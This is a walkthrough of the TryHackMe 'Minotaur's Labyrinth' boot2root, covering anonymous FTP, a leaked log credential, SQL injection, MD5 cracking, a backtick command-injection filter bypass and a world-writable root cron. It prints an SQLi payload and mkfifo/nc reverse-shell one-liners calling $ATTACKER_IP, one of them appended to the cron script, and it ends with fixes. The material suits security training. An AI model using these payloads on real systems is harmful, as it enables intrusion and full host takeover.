@@ -1,0 +1,247 @@
+---
+title: "Minotaur's Labyrinth"
+description: 'Anonymous FTP and a leaked log hand over web creds; SQL injection dumps MD5 hashes, a command-injection filter bypass drops a reverse shell, and a world-writable root cron script finishes the boot2root.'
+date: 2026-07-28
+platform: tryhackme
+room: "Minotaur's Labyrinth"
+roomUrl: 'https://tryhackme.com/room/labyrinth8llv'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'web'
+  - 'sql-injection'
+  - 'password-cracking'
+  - 'md5'
+  - 'command-injection'
+  - 'scheduled-tasks'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'sql injection'
+  - 'weak cryptographic hash'
+  - 'insecure command execution'
+  - 'writable scheduled task'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Minotaur's Labyrinth — Anonymous FTP, a Leaked Log, SQLi, and a World-Writable Root Cron**
+
+_A walkthrough of the "Minotaur's Labyrinth" boot2root on TryHackMe. Anonymous FTP leaks the first flag and two Minotaur-themed hints; a world-readable web log spills a user's password; a SQL-injectable search box dumps MD5 password hashes; a command-injection filter bypass on the "Secret Stuff" page drops a reverse shell for the user flag; and a world-writable root cron script ("he likes to keep things on a timer... literally") gives root._
+
+> Flags, cracked passwords, and the attacker IP are redacted. Minotaur's Labyrinth is an authorized training room on TryHackMe; everything here was performed against a legal practice target. Flag values are shown in the room's own format with `<redacted>`; the plaintext half of any credential is withheld.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**Anonymous FTP** → first flag + the hint _"he likes to keep things on a timer... literally"_ → **gobuster** finds `/logs`, where a log line leaks Daedalus's web password → log in, hit a **SQL-injectable** Person/Creature search → dump the users table, **crack the MD5 hash** (`M!n0taur:<redacted>`) → the "Secret Stuff" echo tool filters most metacharacters, but **backticks slip through** → base64-wrap a bash reverse shell to dodge the filter → shell as `daemon`, grab the **user flag** → `pspy` shows a **root cron** running `/timers/timer.sh`, which is **world-writable (\*\***`-rwxrwxrwx`\***\*)** → append a reverse shell → **root**.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+An all-ports service scan shows an FTP server, a web app, and MariaDB:
+
+```text
+PORT     STATE SERVICE  VERSION
+21/tcp   open  ftp      ProFTPD            # anonymous login allowed
+22/tcp   open  ssh      OpenSSH 8.2p1 Ubuntu
+80/tcp   open  http     Apache 2.4.48 (Unix) PHP/8.0.7   # http-title: Login
+443/tcp  open  ssl/http Apache 2.4.48 (Unix)
+3306/tcp open  mysql    MariaDB 10.3.24 or later (unauthorized)
+```
+
+The nmap script output flags `ftp-anon: Anonymous FTP login allowed` — always the first thread to pull.
+
+### **Step 1 — Anonymous FTP: the first flag and two hints**
+
+Log in as `anonymous` and walk the tree. `pub/` holds a `message.txt` and a hidden `.secret/` directory:
+
+```text
+ftp -A $IP
+# Name: anonymous
+ftp> ls -al pub
+# drwxr-xr-x  .secret
+# -rw-r--r--  message.txt
+ftp> cd pub/.secret
+# -rw-r--r--  flag.txt
+# -rw-r--r--  keep_in_mind.txt
+```
+
+The files give us the FTP flag and, more importantly, two in-character hints:
+
+```text
+flag.txt            -> fl4g{<redacted>}
+message.txt         -> "Daedalus is a clumsy person, he forgets a lot of things
+                        around the labyrinth, have a look around..." -- Minotaur
+keep_in_mind.txt    -> "...he likes to keep things on a timer ... literally"
+```
+
+The names `Daedalus` (a user) and the "timer" hint both pay off later — note them.
+
+### **Step 2 — Web enumeration: a password in the logs**
+
+The site on port 80 is a login page. Directory brute-forcing reveals an API, a logs folder, and phpMyAdmin:
+
+```text
+gobuster dir -u http://$IP/ -w /usr/share/wordlists/dirb/big.txt -t 100 --exclude-length=3562
+# api/         (301)
+# logs/        (301)
+# phpmyadmin   (403)
+# css/ imgs/ js/
+```
+
+Browsing `/logs` exposes an application log, and one line leaks Daedalus's web credentials in cleartext — exactly the "clumsy Daedalus forgets things" hint made literal:
+
+```text
+/logs  ->  ... user=Daedalus  pass=<redacted>   (recovered from the exposed log)
+```
+
+We log in to the web app with those credentials.
+
+### **Step 3 — SQL injection dumps the password hashes**
+
+Inside, a search box queries "People or Creatures." A classic SQL injection payload returns the full user list **and their password hashes** — the search parameter is concatenated straight into the query:
+
+```text
+# e.g.  Minotaur' OR '1'='1    ->  dumps every user row, including password hashes
+```
+
+The dumped hashes are 32 hex characters; `hash-identifier` calls it MD5:
+
+```text
+HASH: 1765db9457f496a39859209ee81fbda4
+[+] MD5
+```
+
+<Callout type="insight">
+
+The app stores passwords as **bare MD5** — no salt, no slow KDF. Unsalted MD5 is effectively reversible against a wordlist (and rainbow tables), so dumping the hash table is the same as dumping plaintext. SQLi that reaches a weak-hash password column is a full credential breach.
+
+</Callout>
+
+### **Step 4 — Crack the hash, log in, second flag**
+
+Feed the hashes to a cracker; the Minotaur account falls instantly:
+
+```text
+# hashcat -m 0 dumped_hashes.txt rockyou.txt   (or an online MD5 lookup)
+# -> M!n0taur:<redacted>
+```
+
+Logging back into the web app as `M!n0taur` unlocks a new area and the **second flag**.
+
+### **Step 5 — Command-injection filter bypass → reverse shell (user flag)**
+
+The unlocked "Secret Stuff" page is an _echo_ tool: whatever you submit is reflected back. A blocklist rejects most commands and metacharacters with:
+
+```text
+You really think this is gonna be possible i fixed this @Deadalus -_- !!!?
+```
+
+But one key character is **not** filtered — the backtick. Wrapping a command in backticks executes it. Reading the handler source (`echo.php`) confirms exactly which characters the filter drops, so we craft around it:
+
+```text
+`cat echo.php`      # reveal the filter, then build a payload it won't block
+```
+
+Because the filter also chokes on some characters in a raw reverse shell, we **base64-encode** the payload and decode it server-side (padding the command with spaces so the base64 output has no trailing `=`, another blocked character):
+
+```text
+# plaintext payload (decoded server-side):
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc $ATTACKER_IP 4444 >/tmp/f
+
+# delivered as:
+`echo <base64-of-the-above> | base64 -d | bash`
+```
+
+Start a listener, submit the payload, and catch the shell as `daemon`:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x
+# $ whoami  -> daemon
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+The user flag lives in another user's home:
+
+```text
+cat /home/user/flag.txt
+# fla9{<redacted>}
+```
+
+### **Step 6 — Privilege escalation: a world-writable root cron**
+
+The `keep_in_mind.txt` hint — _"keep things on a timer... literally"_ — points at cron. `pspy` watches process activity and catches root running a timer script every minute:
+
+```text
+./pspy64
+# CMD: UID=0  PID=...  /usr/sbin/CRON -f
+# CMD: UID=0  PID=...  /bin/sh -c /timers/timer.sh
+```
+
+The script is owned by root but **world-writable**:
+
+```text
+ls -al /timers/timer.sh
+# -rwxrwxrwx 1 root root ... /timers/timer.sh
+```
+
+Since we can write to a file that root executes on a timer, we append a second reverse shell (using `echo`, since `vim`/`nano` aren't usable in this shell):
+
+```text
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc $ATTACKER_IP 4445 >/tmp/f' >> /timers/timer.sh
+```
+
+Within a minute the cron fires and connects back as root:
+
+```text
+nc -lvnp 4445
+# connect from 10.x.x.x
+# whoami -> root
+cat /root/da_king_flek.txt
+# fL4G{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — full host compromise (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* The chain is remote and ends at root:
+
+- **Anonymous FTP + log exposure** leak a working web credential with no authentication.
+- **SQL injection** over a **weak (unsalted MD5)** password store exfiltrates and reverses every user's password.
+- **Command injection** behind an incomplete blocklist yields remote code execution as `daemon`.
+- A **world-writable root cron script** escalates that to full root, from which all data and the host are compromised.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Lock down FTP and the webroot.** Disable anonymous FTP (or restrict it to a non-sensitive path), and never serve application logs from a web-reachable `/logs` directory.
+2. **Parameterize queries.** Use prepared statements/bound parameters for the search feature so user input can never alter the SQL.
+3. **Hash passwords properly.** Replace bare MD5 with bcrypt/argon2; a leaked hash should not equal a leaked password.
+4. **Allow-list, don't blocklist, for command handling** — better yet, don't shell out on user input at all. The `echo.php` filter missed backticks and base64; an allow-list of expected values avoids the whole class.
+5. **Fix cron file permissions.** Root-run scripts like `/timers/timer.sh` must be owned by root and writable only by root (`chmod 700`/`744`).
+
+</Callout>
+
+### **Takeaways**
+
+- **Hints are the map.** "Clumsy Daedalus forgets things" = a leaked credential in the logs; "keep things on a timer" = a cron job. The room narrates its own attack path.
+- **Unsalted MD5 + SQLi = instant account takeover.** The hash column is the password column.
+- **Blocklists leak.** A single missed metacharacter (the backtick) plus base64 encoding defeats a "fixed" filter. Allow-list instead.
+- **World-writable root cron is game over.** `pspy` + a quick `ls -al` on the scheduled script is a standard, high-value privesc check.
+
+Thanks for reading. Minotaur's Labyrinth is a clean boot2root: every twist of the maze is sign-posted by the hints, from anonymous FTP all the way to a timer that runs as root.
